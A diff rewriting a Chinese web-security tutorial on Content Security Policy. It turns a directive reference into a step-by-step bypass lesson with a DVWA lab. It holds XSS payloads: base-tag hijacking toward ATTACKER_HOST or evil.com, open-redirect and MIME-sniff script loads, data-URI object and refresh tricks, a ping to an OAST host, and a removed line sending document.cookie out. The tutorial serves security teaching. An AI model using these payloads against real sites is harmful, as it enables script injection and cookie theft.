@@ -1,176 +1,197 @@
 CSP
 ========================================
 
-CSP是什么？
+本节导学
 ----------------------------------------
-Content Security Policy，简称 CSP，译作内容安全策略。顾名思义，这个规范与内容安全有关，主要是用来定义哪些资源可以被当前页面加载，减少 XSS 的发生。
+- 学完能做到：在任意站点上读出真正生效的 CSP 策略，把它归入"强、弱、形同虚设"三档，并对弱策略给出可落地的绕过路径与证据。
+- 前置知识：XSS 的三种类型与 HTML 解析上下文（见 ``xss/index``），同源与跨域嵌入规则（见 ``xss/sop``）。
+- 在真实工作中的位置：CSP 是 XSS 的最后一道闸，也是众测与 SRC 里最容易被误判成"已修复"的机制。能读准 CSP 的强弱，直接决定你在一处注入点上还要不要再投入。
 
-配置
+原理
 ----------------------------------------
-CSP策略可以通过 HTTP 头信息或者 meta 元素定义。
+CSP（Content Security Policy，内容安全策略）是一份由服务端下发的资源白名单。浏览器渲染页面前先读这份名单，之后所有加载脚本、样式、图片、字体、框架的请求都要拿 URL 去对照，不在名单上的直接拒绝，请求根本不会发出去。
 
-CSP 有三类：
+类比：CSP 像写字楼的门禁白名单。员工卡（已经注入进去的那段 HTML）能进门，但"能进哪几间房、能开哪个柜子"由名单决定。名单写成"任意房间随便进"，等于没装门禁；名单写死"只允许打开某个带编号的抽屉"，才真正有效。
 
-- Content-Security-Policy  (Google Chrome)
-- X-Content-Security-Policy (Firefox)
-- X-WebKit-CSP (WebKit-based browsers, e.g. Safari)
+因果链：
 
-::
+1. 应用存在输出编码缺陷，攻击者能把字符串写进页面。
+2. 注入成立后，浏览器在执行内联脚本前要查 ``script-src``。
+3. 若 ``script-src`` 含 ``'unsafe-inline'``、通配符或过宽的可信域，脚本照常执行，CSP 等于零。
+4. 即使名单收得很紧，只要 ``base-uri``、``object-src``、可信 CDN、仅报告模式留了口子，攻击者就不去破译名单，而是借用名单内的资源完成执行。
 
-    HTTP header :
-    "Content-Security-Policy:" 策略
-    "Content-Security-Policy-Report-Only:" 策略
+一句话判据：CSP 的强度不取决于"有没有这个头"，而取决于 ``script-src`` 里有没有 nonce 或 hash、有没有 ``'unsafe-inline'``。
 
+分类与判断
+----------------------------------------
+按强制力度分三档，判据是"违规时浏览器拦不拦"：
 
-HTTP Content-Security-Policy 头可以指定一个或多个资源是安全的，而Content-Security-Policy-Report-Only则是允许服务器检查（非强制）一个策略。多个头的策略定义由优先采用最先定义的。
+- 强制模式：响应头 ``Content-Security-Policy``，违规请求被直接阻断。
+- 仅报告模式：响应头 ``Content-Security-Policy-Report-Only``，违规只上报不阻断，对攻击者完全不设防，但会暴露站点打算上什么策略。
+- 形同虚设：只有 ``report-uri`` 而没有有效指令，或策略写在 ``meta`` 里却排在注入点之后。判据是页面自身的内联脚本仍在照常执行。
 
-HTML Meta :
-::
+按覆盖面分，判据是"缺哪条指令"：
 
-    <meta http-equiv="content-security-policy" content="策略">
-    <meta http-equiv="content-security-policy-report-only" content="策略">
+- 只限 ``script-src``：图片、``object``、``base`` 全放开，可走 ``base`` 劫持与 ``object`` 加载 HTML。
+- 限了脚本但留宽白名单：白名单域上存在 JSONP、上传、静态托管时，可以从可信域取回可执行内容。
+- 全指令加 nonce：``script-src 'nonce-xxx' 'strict-dynamic'``，此时只剩 nonce 复用与可信域上的 script gadget 两条路。
 
+常用指令与关键字速查：
 
-指令说明
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+- ``default-src``：兜底策略，未单独声明的资源类型都用它。
+- ``script-src`` / ``style-src``：脚本与样式，XSS 攻防的主战场。
+- ``img-src`` / ``media-src`` / ``font-src``：图片、音视频、字体。
+- ``connect-src`` / ``frame-src`` / ``child-src``：请求目标与可嵌入的框架来源。
+- ``object-src`` / ``base-uri`` / ``form-action``：插件类对象、``<base>`` 根 URL、表单提交目标，前两条不受 ``default-src`` 兜底。
+- ``frame-ancestors`` / ``report-uri`` / ``report-to``：谁能嵌套本页，以及违规上报地址。
 
-============    ============
-指令            说明     
-============    ============
-default-src     定义资源默认加载策略
-connect-src     定义 Ajax、WebSocket 等加载策略
-font-src        定义 Font 加载策略
-frame-src       定义 Frame 加载策略
-img-src         定义图片加载策略
-media-src       定义 <audio>、<video> 等引用资源加载策略
-object-src      定义 <applet>、<embed>、<object> 等引用资源加载策略
-script-src      定义 JS 加载策略
-style-src       定义 CSS 加载策略
-base-uri        定义 <base> 根URL策略，不使用default-src作为默认值
-sandbox         值为 allow-forms，对资源启用 sandbox
-report-uri      值为 /report-uri，提交日志
-============    ============
+关键字：``'none'`` 全禁；``'self'`` 仅同源；``'unsafe-inline'`` 允许内联脚本与事件属性；``'unsafe-eval'`` 允许 ``eval`` 一类动态执行；``'nonce-<base64>'`` 允许标签上 nonce 匹配的脚本；``'sha256-<base64>'`` 允许 hash 匹配的代码块；``'strict-dynamic'`` 只信任脚本自己插入的脚本。
 
-关键字
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-- ``-``
-    - 允许从任意url加载，除了 ``data:`` ``blob:`` ``filesystem:`` ``schemes``
-    - e.g. ``img-src -``
-- ``none``
-    - 禁止从任何url加载资源
-    - e.g. ``object-src 'none'``
-- ``self``
-    - 只可以加载同源资源
-    - e.g. ``img-src 'self'``
-- ``data:``
-    - 可以通过data协议加载资源
-    - e.g. ``img-src 'self' data:``
-- ``domain.example.com``
-    - e.g. ``img-src domain.example.com``
-    - 只可以从特定的域加载资源
-- ``\*.example.com``
-    - e.g. ``img-src \*.example.com``
-    - 可以从任意example.com的子域处加载资源
-- ``https://cdn.com``
-    - e.g. ``img-src https://cdn.com``
-    - 只能从给定的域用https加载资源
-- ``https:``
-    - e.g. ``img-src https:``
-    - 只能从任意域用https加载资源
-- ``unsafe-inline``
-    - 允许内部资源执行代码例如style attribute,onclick或者是sicript标签
-    - e.g. ``script-src 'unsafe-inline'``
-- ``unsafe-eval``
-    - 允许一些不安全的代码执行方式，例如js的eval()
-    - e.g. ``script-src 'unsafe-eval'``
-- ``nonce-<base64-value>'``
-    - 使用随机的nonce，允许加载标签上nonce属性匹配的标签
-    - e.g. ``script-src 'nonce-bm9uY2U='``
-- ``<hash-algo>-<base64-value>'``
-    - 允许hash值匹配的代码块被执行
-    - e.g. ``script-src 'sha256-<base64-value>'``
+历史头名：Chrome 用 ``Content-Security-Policy``，Firefox 曾用 ``X-Content-Security-Policy``，WebKit 曾用 ``X-WebKit-CSP``，现在只需认第一个。多个同名头并存时，浏览器按最先出现的那个生效。
 
-配置范例
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-
-允许执行内联 JS 代码，但不允许加载外部资源
-::
-
-    Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline';
-
-
-Bypass
----------------------------------------
-
-预加载
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-浏览器为了增强用户体验，让浏览器更有效率，就有一个预加载的功能，大体是利用浏览器空闲时间去加载指定的内容，然后缓存起来。这个技术又细分为DNS-prefetch、subresource、prefetch、preconnect、prerender。
-
-HTML5页面预加载是用link标签的rel属性来指定的。如果csp头有unsafe-inline，则用预加载的方式可以向外界发出请求，例如
+前置知识速查
+----------------------------------------
+读头。任何页面都能先用一条命令把策略捞出来：
 
 ::
 
-    <!-- 预加载某个页面 -->
-    <link rel='prefetch' href='http://xxxx'><!-- firefox -->
-    <link rel='prerender' href='http://xxxx'><!-- chrome -->
-    <!-- 预加载某个图片 -->
-    <link rel='prefetch' href='http://xxxx/x.jpg'>
-    <!-- DNS 预解析 -->
-    <link rel="dns-prefetch" href="http://xxxx">
-    <!-- 特定文件类型预加载 -->
-    <link rel='preload' href='//xxxxx/xx.js'><!-- chrome -->
+    curl -sI http://TARGET/ | grep -i "content-security-policy"
+    应看到：Content-Security-Policy: default-src 'self'; script-src 'self'
 
-另外，不是所有的页面都能够被预加载，当资源类型如下时，将阻止预加载操作：
-
-- URL中包含下载资源
-- 页面中包含音频、视频
-- POST、PUT和DELET操作的ajax请求
-- HTTP认证
-- HTTPS页面
-- 含恶意软件的页面
-- 弹窗页面
-- 占用资源很多的页面
-- 打开了chrome developer tools开发工具
-
-MIME Sniff
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-举例来说，csp禁止跨站读取脚本，但是可以跨站读img，那么传一个含有脚本的img，再``<script href='http://xxx.com/xx.jpg'>``，这里csp认为是一个img，绕过了检查，如果网站没有回正确的mime type，浏览器会进行猜测，就可能加载该img作为脚本
-
-302跳转
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-对于302跳转绕过CSP而言，实际上有以下几点限制：
-
-- 跳板必须在允许的域内。
-- 要加载的文件的host部分必须跟允许的域的host部分一致
-
-iframe
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-当可以执行代码时，可以创建一个源为 ``css`` ``js`` 等静态文件的frame，在配置不当时，该frame并不存在csp，则在该frame下再次创建frame，达到bypass的目的。同理，使用 ``../../../`` ``/%2e%2e%2f`` 等可能触发服务器报错的链接也可以到达相应的目的。
-
-base-uri
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-当script-src为nonce或无限制，且base-uri无限制时，可通过 ``base`` 标签修改根URL来bypass，如下加载了http://evil.com/main.js
+两种下发位置。头优先，``meta`` 只对当前文档有效，且必须出现在被注入点之前：
 
 ::
 
-    <base href="http://evil.com/">
+    <meta http-equiv="content-security-policy" content="script-src 'self'">
+    <meta http-equiv="content-security-policy-report-only" content="script-src 'self'">
+
+nonce 的正确形态。服务端每次响应生成新的随机值，并同步写进标签：
+
+::
+
+    Content-Security-Policy: script-src 'nonce-bm9uY2U='
+    <script nonce="bm9uY2U=">console.log(1)</script>
+
+环境准备
+----------------------------------------
+准备一个能改响应头的本地站点，把策略逐条试出来：
+
+::
+
+    docker run -d --name csp-lab -p PORT:80 vulnerables/web-dvwa
+
+分步实操
+----------------------------------------
+Step 1：确认策略是否存在
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：先看响应头，避免对没有 CSP 的站点讨论绕过。
+
+::
+
+    curl -sI http://TARGET/ | grep -i "content-security-policy"
+    应看到：一行完整的策略，或完全没有输出
+
+怎么判读：完全没有输出说明该站对 XSS 没有浏览器侧防护，直接回到注入本身；只有 ``-Report-Only`` 说明完全不阻断，可以当无 CSP 处理。
+
+Step 2：逐条核对策略强度
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：把策略抄下来，按"有没有 nonce/hash、有没有 unsafe-inline、有没有通配符"打三个勾。
+
+::
+
+    Content-Security-Policy: default-src 'self'; script-src 'self' 'unsafe-inline'; object-src 'none'
+
+怎么判读：只要 ``script-src`` 出现 ``'unsafe-inline'``、``*``、``http:``、``https:`` 任一，普通 payload 即可执行。反过来看到 ``'nonce-...'`` 或 ``'sha256-...'``，才需要考虑绕过。
+
+Step 3：用脚本证明拦截点
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：在注入点分别贴内联脚本与外部脚本，看控制台报哪条指令。
+
+::
+
+    <script>alert(document.domain)</script>
+    <img src=x onerror=alert(document.domain)>
+
+应看到：前者报 ``Refused to execute inline script``，后者报 ``Refused to load the image`` 或事件属性被拦。两条都报错说明策略确实在跑，此时才进入绕过。
+
+Step 4：base-uri 缺失时的 base 劫持
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：策略用 nonce 保护内联脚本、但没写 ``base-uri`` 时，改根 URL 让相对路径脚本去攻击者那里取。
+
+::
+
+    <base href="http://ATTACKER_HOST/">
     <script nonce="correct value" src="/main.js"></script>
 
-其他
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-- location 绕过
-- 可上传SVG时，通过恶意SVG绕过同源站点
-- 存在CRLF漏洞且可控点在CSP上方时，可以注入HTTP响应中影响CSP解析
-- CND Bypass，如果网站信任了某个CDN, 那么可利用相应CDN的静态资源bypass
-- Angular versions <1.5.9 >=1.5.0，存在漏洞 `Git Pull Request <https://github.com/angular/angular.js/pull/15346>`_
-- jQuery sourcemap 
-    ::
+应看到：页面里原本相对路径加载的脚本改从 ``ATTACKER_HOST`` 请求，控制台不再报 CSP 违规。判读要点是"页面还存在至少一个相对路径的 ``<script src>``"，否则劫持不到。
 
-        document.write(`<script>
-        //@        sourceMappingURL=http://xxxx/`+document.cookie+`<\/script>`);``
-- a标签的ping属性
-- For FireFox ``<META HTTP-EQUIV="refresh" CONTENT="0; url=data:text/html;base64,PHNjcmlwdD5hbGVydCgnSWhhdmVZb3VOb3cnKTs8L3NjcmlwdD4=">``
-- ``<link rel="import" />``
-- ``<meta http-equiv="refresh" content="0; url=http://...." />``
-- 仅限制 ``script-src`` 时：
-    - ``<object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>``
+Step 5：MIME Sniff 借道图片
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：策略禁跨站读脚本但允许读图片时，把 JS 内容存成图片后缀再当脚本引入。
+
+::
+
+    <script src="http://TARGET/upload/avatar.jpg"></script>
+
+应看到：服务器返回的 ``Content-Type`` 不是 ``text/html`` 且缺少 ``X-Content-Type-Options: nosniff`` 时，浏览器会按内容猜成脚本并执行。判读时先 ``curl -I`` 看这两个头，全缺才值得尝试。
+
+Step 6：302 跳转绕白名单
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：白名单只放行了某个域，就在该域上找一个可跳转的地址。
+
+::
+
+    <script src="http://trusted.example.com/redirect?url=http://ATTACKER_HOST/x.js"></script>
+
+应看到：跳板域存在开放跳转且响应让浏览器跟随到攻击者域时脚本执行。这条路有两个硬限制：跳板必须在允许的域内，最终文件的 host 必须与允许域的 host 一致，跨 host 的跳转会被拦。
+
+Step 7：iframe 与路径穿越制造无策略文档
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：找静态目录（css、js、img）下的响应，它们常常不带 CSP 头。
+
+::
+
+    <iframe src="http://TARGET/static/css/../../upload/x.html"></iframe>
+
+应看到：frame 内文档自身没有 CSP，可在此文档里执行脚本，再用 ``parent`` 或 ``postMessage`` 影响外层页面。判读时对比静态目录与外层页面的响应头差异，``../`` 与 ``/%2e%2e%2f`` 都可能命中。
+
+Step 8：剩余入口排队试
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+做什么：上面都不通时，按浏览器特性清单逐个试，不必一次全上。
+
+::
+
+    <meta http-equiv="refresh" content="0; url=data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg==">
+    <object data="data:text/html;base64,PHNjcmlwdD5hbGVydCgxKTwvc2NyaXB0Pg=="></object>
+    <link rel="import" href="http://ATTACKER_HOST/x.html">
+    <a href="http://ATTACKER_HOST/" ping="http://OAST_DOMAIN/ping">click</a>
+
+应看到：仅限制 ``script-src`` 而未限 ``object-src``、``navigate-to`` 时，前两条能执行；``ping`` 只在用户点击时把请求发到 OAST_DOMAIN。另外三条历史路径仍有效：可上传 SVG 时用恶意 SVG 越过同源限制；CSP 之上存在 CRLF 注入时可改写响应头本身；站点信任某 CDN 时可直接用该 CDN 上的静态资源。Angular 1.5.0 至 1.5.9 存在已知绕过，jQuery 的 ``document.write`` 结合 ``sourceMappingURL`` 也能带出 ``document.cookie``。
+
+验证与判读
+----------------------------------------
+成功的判据有三条：payload 在响应或运行时 DOM 里原样出现；浏览器确实执行了它（弹窗，或 OAST_DOMAIN 收到带 Cookie 的请求）；执行上下文属于目标源。失败时先查三件事：策略是否在注入点之后才下发（``meta`` 位置错误或被注释包住）；被拦的是哪条指令（看控制台原文，别猜）；payload 是否根本没进 HTML（回到上下文判断，见 ``xss/index``）。
+
+常见坑
+----------------------------------------
+- 只看 ``X-XSS-Protection`` 就当有防护。它是浏览器旧过滤器，与 CSP 无关，且现代浏览器已移除。
+- 把 ``-Report-Only`` 当成拦截。它只上报，攻击照常成立。
+- 见到 CSP 就放弃。先读 ``script-src``，弱策略的绕过成本往往低于重新找注入点。
+- 忽略 ``base-uri`` 与 ``object-src``。这两条不受 ``default-src`` 兜底，是最常见的缺口。
+
+练习
+----------------------------------------
+1. 用 ``curl -sI`` 收集三个不同站点的 CSP，按本节的四档分类，逐条写出判据。
+2. 在本地搭一个 ``script-src 'self'`` 的页面，验证 base 劫持与 ``object`` 加载 data URI 两条路。
+3. 综合题：目标策略为 ``default-src 'self'; script-src 'nonce-r4nd0m'; img-src *``，注入点位于 ``<body>`` 内。设计一条不需要 nonce 的执行链，并说明每一步的判据。
+
+小结
+----------------------------------------
+CSP 是资源白名单，判强度只看 ``script-src`` 的形状；弱策略走 base 劫持、可信域、MIME 嗅探，强策略只剩 nonce 复用与 gadget。
+
+参考链接
+----------------------------------------
+- `MDN: Content Security Policy <https://developer.mozilla.org/en-US/docs/Web/HTTP/CSP>`_
+- `content-security-policy.com <https://content-security-policy.com/>`_
+- `Google CSP Evaluator <https://csp-evaluator.withgoogle.com/>`_
+- `PortSwigger: CSP bypass <https://portswigger.net/web-security/cross-site-scripting/content-security-policy>`_
